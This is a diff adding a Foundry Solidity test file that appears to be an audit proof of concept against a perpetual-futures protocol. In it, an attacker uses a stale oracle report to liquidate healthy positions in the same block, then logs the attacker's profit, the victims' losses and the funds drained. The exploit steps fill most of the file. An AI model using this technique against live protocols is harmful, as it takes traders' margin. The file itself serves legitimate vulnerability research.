@@ -1,0 +1,252 @@
+// SPDX-License-Identifier: GPL-3.0-or-later
+pragma solidity 0.8.30;
+
+import {Base} from "../UnitBase.sol";
+import {Perp} from "../../src/Perp.sol";
+import {console2} from "forge-std/console2.sol";
+import {SafeTransferLib} from "@solady/src/utils/SafeTransferLib.sol";
+import {FixedPointMathLib} from "@solady/src/utils/FixedPointMathLib.sol";
+import "../../src/libraries/Constants.sol";
+import "../../src/libraries/Structs.sol";
+import "../../src/libraries/Errors.sol";
+
+/// @dev economics of the mark-priced, uncapped liquidation fee under index deviation
+contract LiqFeeEcon is Base {
+    using SafeTransferLib for address;
+    using FixedPointMathLib for *;
+
+    Perp public perp;
+    address public LP = makeAddr("LP");
+    address public VICTIM = makeAddr("VICTIM");
+    address public ATTACKER = makeAddr("ATTACKER");
+
+    uint128 public LP_LIQ = 200_000_000_000;
+    int128 public VSIZE = 100e6; // 100 perps @ ~$50 = ~$5,000 notional
+
+    function setUp() public override {
+        super.setUp();
+        perp = Perp(
+            PERP_FACTORY.createPerp(PERP_OWNER, PERP_NAME, PERP_SYMBOL, PERP_TOKEN_URI, modules, EMA_WINDOW, PERP_SALT)
+        );
+        vm.warp(1_000_000);
+    }
+
+    function fund(address who, uint128 amt) internal {
+        deal(USDC, who, USDC.balanceOf(who) + amt);
+        vm.prank(who);
+        USDC.safeApprove(address(perp), type(uint256).max);
+    }
+
+    function spotX96() internal view returns (uint256 p) {
+        (,, p,) = perp.poolState();
+    }
+
+    function usd(uint256 x96) internal pure returns (uint256) {
+        return x96 * 1e6 / Q96;
+    }
+
+    function openDepth() internal {
+        fund(LP, 5_000_000e6);
+        vm.prank(LP);
+        perp.openMaker(
+            OpenMakerParams({
+                holder: LP,
+                margin: 2_500_000e6,
+                tickLower: 30000,
+                tickUpper: 48000,
+                liquidity: LP_LIQ,
+                maxAmt0In: MAX_AMT0_IN,
+                maxAmt1In: MAX_AMT1_IN
+            })
+        );
+    }
+
+    /// @dev open a healthy short at `marginBps` of notional, settle emas, then land a stale
+    ///      report `devBps` above the honest index and liquidate it in full.
+    function _run(uint256 marginBps, uint256 devBps) internal {
+        openDepth();
+
+        uint256 notional0 = uint256(uint128(VSIZE)).fullMulDiv(spotX96(), Q96);
+        uint128 vmargin = uint128(notional0 * marginBps / 10_000);
+
+        fund(VICTIM, 100_000e6);
+        vm.prank(VICTIM);
+        uint256 vp = perp.openTaker(
+            OpenTakerParams({holder: VICTIM, margin: vmargin, perpDelta: -int256(VSIZE), amt1Limit: MIN_AMT1_OUT})
+        );
+
+        vm.warp(block.timestamp + 2 hours);
+        perp.touch(); // emas snap to honest spot/index in this block
+
+        // healthy before the spike?
+        vm.prank(ATTACKER);
+        try perp.liquidateTaker(vp, ATTACKER, uint128(VSIZE)) {
+            console2.log("!! liquidatable BEFORE spike");
+        } catch {
+            console2.log("healthy before spike: yes");
+        }
+
+        // same block: land the withheld/stale signed report
+        updateBeacon(INITIAL_INDEX * (10_000 + devBps) / 10_000);
+
+        uint256 aBal0 = USDC.balanceOf(ATTACKER);
+        uint256 vBal0 = USDC.balanceOf(VICTIM);
+        uint256 perpBal0 = USDC.balanceOf(address(perp));
+        SolvencyState memory s0 = perp.solvencyState();
+        FeeFund memory f0 = perp.feeFund();
+
+        uint256 g0 = gasleft();
+        vm.prank(ATTACKER);
+        try perp.liquidateTaker(vp, ATTACKER, uint128(VSIZE)) {
+            uint256 gas = g0 - gasleft();
+            SolvencyState memory s1 = perp.solvencyState();
+            FeeFund memory f1 = perp.feeFund();
+            console2.log("margin bps / dev bps ", marginBps, devBps);
+            console2.log("notional (usdc)      ", notional0);
+            console2.log("victim margin        ", vmargin);
+            console2.log("ATTACKER PROFIT      ", USDC.balanceOf(ATTACKER) - aBal0);
+            console2.log("victim returned      ", USDC.balanceOf(VICTIM) - vBal0);
+            console2.log("victim total loss    ", vmargin - (USDC.balanceOf(VICTIM) - vBal0));
+            console2.log("perp usdc drained    ", perpBal0 - USDC.balanceOf(address(perp)));
+            console2.log("insurance  before/aft", f0.insurance, f1.insurance);
+            console2.log("badDebt    before/aft", s0.badDebt, s1.badDebt);
+            console2.log("gas                  ", gas);
+        } catch (bytes memory err) {
+            console2.log("margin bps / dev bps ", marginBps, devBps);
+            console2.log("REVERT:");
+            console2.logBytes(err);
+        }
+    }
+
+    function test_dev_0() public {
+        _run(1200, 0);
+    }
+
+    function test_dev_10pct() public {
+        _run(1200, 1000);
+    }
+
+    function test_dev_20pct() public {
+        _run(1200, 2000);
+    }
+
+    function test_dev_50pct() public {
+        _run(1200, 5000);
+    }
+
+    function test_dev_100pct() public {
+        _run(1200, 10_000);
+    }
+
+    function test_dev_500pct() public {
+        _run(1200, 50_000);
+    }
+
+    /// @dev partial liquidation with an oversized fee: does it revert?
+    function test_partialLiquidationOversizedFee() public {
+        openDepth();
+        uint256 notional0 = uint256(uint128(VSIZE)).fullMulDiv(spotX96(), Q96);
+        uint128 vmargin = uint128(notional0 * 12 / 100);
+
+        fund(VICTIM, 100_000e6);
+        vm.prank(VICTIM);
+        uint256 vp = perp.openTaker(
+            OpenTakerParams({holder: VICTIM, margin: vmargin, perpDelta: -int256(VSIZE), amt1Limit: MIN_AMT1_OUT})
+        );
+        vm.warp(block.timestamp + 2 hours);
+        perp.touch();
+        updateBeacon(INITIAL_INDEX * 25);
+
+        uint256 aBal0 = USDC.balanceOf(ATTACKER);
+        vm.prank(ATTACKER);
+        try perp.liquidateTaker(vp, ATTACKER, uint128(VSIZE) / 2) {
+            console2.log("partial ok, fee", USDC.balanceOf(ATTACKER) - aBal0);
+        } catch (bytes memory err) {
+            console2.log("partial REVERT:");
+            console2.logBytes(err);
+        }
+    }
+
+    /// @dev how much notional can be closed in ONE block before the +-10% band bites?
+    function test_bandCapPerBlock() public {
+        openDepth();
+        fund(VICTIM, 5_000_000e6);
+
+        uint256 opened;
+        uint256[] memory ids = new uint256[](40);
+        uint256 n;
+        // open a book of 40 shorts of 100 perps each
+        for (uint256 i; i < 40; ++i) {
+            uint256 notional = uint256(uint128(VSIZE)).fullMulDiv(spotX96(), Q96);
+            vm.prank(VICTIM);
+            try perp.openTaker(
+                OpenTakerParams({
+                    holder: VICTIM,
+                    margin: uint128(notional * 12 / 100),
+                    perpDelta: -int256(VSIZE),
+                    amt1Limit: MIN_AMT1_OUT
+                })
+            ) returns (uint256 id) {
+                ids[n++] = id;
+                opened += notional;
+            } catch {
+                break;
+            }
+        }
+        console2.log("shorts opened      ", n);
+        console2.log("short notional     ", opened);
+        console2.log("spot after opens   ", usd(spotX96()));
+
+        vm.warp(block.timestamp + 2 hours);
+        perp.touch();
+        updateBeacon(INITIAL_INDEX * 15 / 10); // +50%
+
+        uint256 aBal0 = USDC.balanceOf(ATTACKER);
+        uint256 closed;
+        for (uint256 i; i < n; ++i) {
+            vm.prank(ATTACKER);
+            try perp.liquidateTaker(ids[i], ATTACKER, uint128(VSIZE)) {
+                closed++;
+            } catch (bytes memory err) {
+                console2.log("stopped at i =", i);
+                console2.logBytes(err);
+                break;
+            }
+        }
+        console2.log("liquidated in block", closed);
+        console2.log("attacker profit    ", USDC.balanceOf(ATTACKER) - aBal0);
+        console2.log("spot after         ", usd(spotX96()));
+    }
+
+    /// @dev downward manipulation on a healthy LONG (mark floored at ~P/2)
+    function test_downwardOnLong(uint256 devDownBps) internal {
+        openDepth();
+        uint256 notional0 = uint256(uint128(VSIZE)).fullMulDiv(spotX96(), Q96);
+        uint128 vmargin = uint128(notional0 * 12 / 100);
+        fund(VICTIM, 100_000e6);
+        vm.prank(VICTIM);
+        uint256 vp = perp.openTaker(
+            OpenTakerParams({holder: VICTIM, margin: vmargin, perpDelta: int256(VSIZE), amt1Limit: MAX_AMT1_IN})
+        );
+        vm.warp(block.timestamp + 2 hours);
+        perp.touch();
+        updateBeacon(INITIAL_INDEX * (10_000 - devDownBps) / 10_000);
+        uint256 aBal0 = USDC.balanceOf(ATTACKER);
+        uint256 vBal0 = USDC.balanceOf(VICTIM);
+        vm.prank(ATTACKER);
+        try perp.liquidateTaker(vp, ATTACKER, uint128(VSIZE)) {
+            console2.log("down dev bps       ", devDownBps);
+            console2.log("notional           ", notional0);
+            console2.log("ATTACKER PROFIT    ", USDC.balanceOf(ATTACKER) - aBal0);
+            console2.log("victim loss        ", vmargin - (USDC.balanceOf(VICTIM) - vBal0));
+        } catch (bytes memory err) {
+            console2.log("down dev bps       ", devDownBps);
+            console2.log("REVERT:");
+            console2.logBytes(err);
+        }
+    }
+
+    function test_down_20pct() public { test_downwardOnLong(2000); }
+    function test_down_50pct() public { test_downwardOnLong(5000); }
+    function test_down_99pct() public { test_downwardOnLong(9900); }
+}
